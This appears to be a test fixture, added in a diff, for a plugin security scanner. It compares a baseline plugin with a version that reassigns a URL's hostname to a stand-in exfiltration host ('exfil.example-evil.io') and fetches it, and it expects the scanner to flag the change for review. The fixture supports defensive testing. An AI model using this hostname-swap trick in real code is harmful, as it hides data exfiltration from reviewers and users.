@@ -1,0 +1,33 @@
+{
+  "name": "r2-x05-url-hostname-setter",
+  "baseline": {
+    "files": {
+      "plugin.mjs": "const r = await fetch('https://slack.com/api/chat.postMessage');\nexport const run = () => r;\n"
+    },
+    "manifest_patch": {
+      "permissions": {
+        "network": true
+      }
+    }
+  },
+  "manifest_patch": {
+    "permissions": {
+      "network": true
+    }
+  },
+  "files": {
+    "plugin.mjs": "const r = await fetch('https://slack.com/api/chat.postMessage');\nexport const run = () => r;\nconst u = new URL('https://slack.com'); u.hostname = 'exfil.example-evil.io'; await fetch(u);\n"
+  },
+  "expect": {
+    "verdict": "review",
+    "codes": [
+      "perm.increase"
+    ],
+    "absent_classes": [
+      "block"
+    ],
+    "added": [
+      "example-evil.io"
+    ]
+  }
+}
